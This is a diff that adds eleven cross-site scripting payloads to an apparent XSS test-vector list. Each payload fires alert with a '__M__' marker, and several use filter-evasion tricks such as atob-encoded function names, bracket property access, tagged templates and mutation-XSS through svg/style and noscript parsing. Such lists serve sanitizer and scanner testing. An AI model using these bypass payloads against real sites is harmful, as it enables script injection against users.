@@ -26,3 +26,14 @@
 <img/src=x onerror=alert('__M__')>
 <video poster=javascript:alert('__M__')></video>
 <isindex action="javascript:alert('__M__')" type=image>
+<script>window['alert']('__M__')</script>
+<script>window["alert"]('__M__')</script>
+<script>top['alert']('__M__')</script>
+<img src=x onerror="window['alert']('__M__')">
+<img src=x onerror="window[atob('YWxlcnQ=')]('__M__')">
+<script>window[atob('YWxlcnQ=')]('__M__')</script>
+<script>setTimeout`alert('__M__')`</script>
+<svg onload=top["al"+"ert"]('__M__')>
+<iframe srcdoc="&lt;script&gt;alert('__M__')&lt;/script&gt;"></iframe>
+<svg><style><img src=x onerror=alert('__M__')></style></svg>
+<noscript><p title="</noscript><img src=x onerror=alert('__M__')>">
